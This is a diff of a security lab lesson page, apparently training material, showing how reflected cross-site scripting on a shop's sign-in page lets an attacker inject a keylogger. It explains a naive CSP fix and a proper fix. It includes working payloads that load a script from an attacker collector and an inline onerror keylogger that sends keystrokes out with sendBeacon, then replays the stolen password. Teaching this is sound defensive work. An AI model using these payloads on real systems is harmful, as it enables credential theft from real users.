@@ -10,7 +10,20 @@ order: 140
 cwe: CWE-79
 severity: 3
 severity_reason: Records one victim's password as they type it
-guide-1-field: customer
+guide-5-field: customer
+guide-6-field: secret
+guide-6-submit: default
+guide-1-why: The page prints `msg` as HTML, so the link writes part of the real sign-in page. After the notice, its `<script>` loads `k.js` from the attacker's collector.
+guide-2-why: The victim bot plays Erik: it opens the link, types his username and password key by key and presses Enter. `k.js` sees every key and sends them on submit.
+guide-3-why: The collector's log: the newest `POST /k` line ends with what Erik typed, his username and his password (Tab and Enter became spaces).
+guide-4-why: The attacker now uses the password in their own browser, the Victim pane: the shop's ordinary sign-in page.
+guide-5-why: Erik's username, as the keylogger recorded it.
+guide-6-why: His password, from the same line. The shop signs us in as Erik: a password keeps working after he signs out.
+guide-7-why: The naive fix sends `script-src 'self' 'unsafe-inline'`. `k.js` is on another origin, so Erik's browser refuses to load it, and nothing is sent.
+guide-8-why: `'unsafe-inline'` still allows handler attributes. This `onerror` sets `document.onkeydown` to collect the keys and `document.onsubmit` to send them with `sendBeacon`: no script file needed.
+guide-9-why: The same kind of log line, sent by the inline handler: Erik's username and password again.
+guide-10-why: Fixed never prints text from the link. The attacker's link opens a sign-in page with no notice and no script.
+guide-11-why: `msg=expired` is a code: the page shows the one sentence the shop wrote for it, encoded.
 cheatsheet: https://cheatsheetseries.owasp.org/cheatsheets/Cross_Site_Scripting_Prevention_Cheat_Sheet.html
 source: shop/src/variants/xss-keylogger
 ---
@@ -18,8 +31,8 @@ source: shop/src/variants/xss-keylogger
 ## What
 
 When a session times out, Nordvik's shop sends the customer back to the sign-in page with a notice in
-the address: `login?msg=Your session has expired. Please sign in again.` The page prints `msg` above the
-form, exactly as the link says.
+the address, such as `login?msg=Please sign in.` The page prints `msg` above the form, exactly as the
+link says.
 
 So whoever writes the link writes part of the sign-in page. The attacker emails Erik, a customer, a link
 to the real shop's real sign-in page. Its notice reads as usual, and after the text it loads a
@@ -30,27 +43,20 @@ to the attacker: his username and his password. This is reflected cross-site scr
 ## Demo
 
 Erik is played by the **victim bot**: a headless browser in the lab that opens the link, then types his
-username and password key by key and presses Enter, as a person does. You can also play Erik yourself in
-the Victim pane: open the link, then sign in as
+username and password key by key and presses Enter, as a person does.
 
-```victim
-erik.lund
-```
-
-with the password `lingonberry-2021`. Type them; the keylogger records key presses, not pasted text.
-
-**1. Vulnerable.** This is the link the attacker emails. The notice is the real one, and the
-`<script>` after it loads `k.js` from the attacker's collector, `{{collector}}`:
+**1. Vulnerable.** This is the link the attacker emails. The notice is a real one, and the `<script>`
+after it loads `k.js` from the attacker's collector, `{{collector}}`:
 
 ```victim-link
-login?msg=Your session has expired. Please sign in again.<script src=//{{collector}}/k.js></script>
+login?msg=Please sign in.<script src=//{{collector}}/k.js></script>
 ```
 
-The page looks exactly like the shop's sign-in page with its usual notice. Now Erik follows the link and
-signs in (a bot path is one word, so its spaces are written `%20`):
+The page looks exactly like the shop's sign-in page with an ordinary notice. Now Erik follows the link
+and signs in (a bot path is one word, so its spaces are written `%20`):
 
 ```victim-bot
-erik-follows-link login?msg=Your%20session%20has%20expired.%20Please%20sign%20in%20again.<script%20src=//{{collector}}/k.js></script>
+erik-follows-link login?msg=Please%20sign%20in.<script%20src=//{{collector}}/k.js></script>
 ```
 
 Erik is on his account page, and nothing looked wrong. The collector logged `GET /k.js`, then what the
@@ -60,41 +66,41 @@ keylogger sent when the form was submitted: the page, and every key Erik pressed
 grep 'POST /k' ~/collector.log | tail -1
 ```
 
-The last two words are the username and the password (Tab and Enter became spaces). Take them:
+The last two words are the username and the password. The attacker uses them in their own browser,
+the Victim pane. Open the shop's sign-in page:
 
-```attacker-terminal
-set -- $(grep 'POST /k' ~/collector.log | tail -1 | awk '{print $(NF-1), $NF}'); echo "customer=$1 secret=$2"
+```victim-link
+login
 ```
 
-And sign in as Erik. The shop sends you to his account:
+and sign in as Erik:
 
-```attacker-terminal
-curl -s -c ~/shop.jar -o /dev/null -w '%{http_code} -> %{redirect_url}\n' -X POST http://shop:3000/v/xss-keylogger/vulnerable/login --data-urlencode "customer=$1" --data-urlencode "secret=$2"
+```victim
+erik.lund
 ```
 
-```attacker-terminal
-curl -s -b ~/shop.jar http://shop:3000/v/xss-keylogger/vulnerable/account | grep -o 'Welcome back, [^<]*'
+```victim
+lingonberry-2021
 ```
 
-`Welcome back, erik.lund`. Unlike a stolen session, a password keeps working after Erik signs out, and
-on every other site where he uses it.
+"Welcome back, erik.lund": his account. Unlike a stolen session, a password keeps working after Erik
+signs out, and on every other site where he uses it.
 
 **2. Naive fix.** Switch to *Naive fix* (press `2`). The naive fix adds a Content-Security-Policy:
 `script-src 'self' 'unsafe-inline'`. Have Erik follow the same link:
 
 ```victim-bot
-erik-follows-link login?msg=Your%20session%20has%20expired.%20Please%20sign%20in%20again.<script%20src=//{{collector}}/k.js></script>
+erik-follows-link login?msg=Please%20sign%20in.<script%20src=//{{collector}}/k.js></script>
 ```
 
 The trace shows `blocked by CSP: Loading the script 'http://{{collector}}/k.js' violates…`, and the
 collector got nothing: `k.js` is on another origin, and the policy allows scripts only from the shop.
 But the notice is still printed raw, and `'unsafe-inline'` allows every inline script and event
-handler. So the attacker writes the keylogger into the link itself, as an `onerror` handler (with
-`window.`: inside a handler, a bare `addEventListener` is the image's own). The `%20`s in this link,
-including the one inside `'%20'`, are spaces once the shop decodes the link:
+handler. So the attacker writes the keylogger into the link itself, as an `onerror` handler that
+listens on the whole `document`. The `%20` inside `'%20'` is a space once the shop decodes the link:
 
 ```victim-bot
-erik-follows-link login?msg=Your%20session%20has%20expired.%20Please%20sign%20in%20again.<img%20src=x%20onerror="let%20b='';window.addEventListener('keydown',e=>{b=b.concat(e.key.length>1?'%20':e.key)},true);window.addEventListener('submit',()=>navigator.sendBeacon('//{{collector}}/k',b),true)">
+erik-follows-link login?msg=Please%20sign%20in.<img%20src=x%20onerror="let%20b='';document.onkeydown=e=>{b=b.concat(e.key.length>1?'%20':e.key)};document.onsubmit=()=>navigator.sendBeacon('//{{collector}}/k',b)">
 ```
 
 ```attacker-terminal
@@ -104,10 +110,20 @@ grep 'POST /k' ~/collector.log | tail -1
 `POST /k erik.lund lingonberry-2021`: the same password, with no script file. The policy has no
 `connect-src`, so `sendBeacon` may send it anywhere.
 
-**3. Fixed.** Switch to *Fixed* (press `3`) and press Run on both of Erik's links again. The sign-in
-page shows no notice at all, Erik signs in, and nothing reaches the collector. Open
-`login?msg=expired` in the Victim pane: that is the link the fixed shop sends, and it shows the real
-notice.
+**3. Fixed.** Switch to *Fixed* (press `3`) and open the attacker's link again:
+
+```victim-link
+login?msg=Please sign in.<script src=//{{collector}}/k.js></script>
+```
+
+The sign-in page shows no notice at all, and nothing loads from the collector: press Run on Erik's
+links and he signs in, and nothing reaches it. This is the link the fixed shop sends itself:
+
+```victim-link
+login?msg=expired
+```
+
+It shows the real notice, "Your session has expired. Please sign in again."
 
 ## Why
 
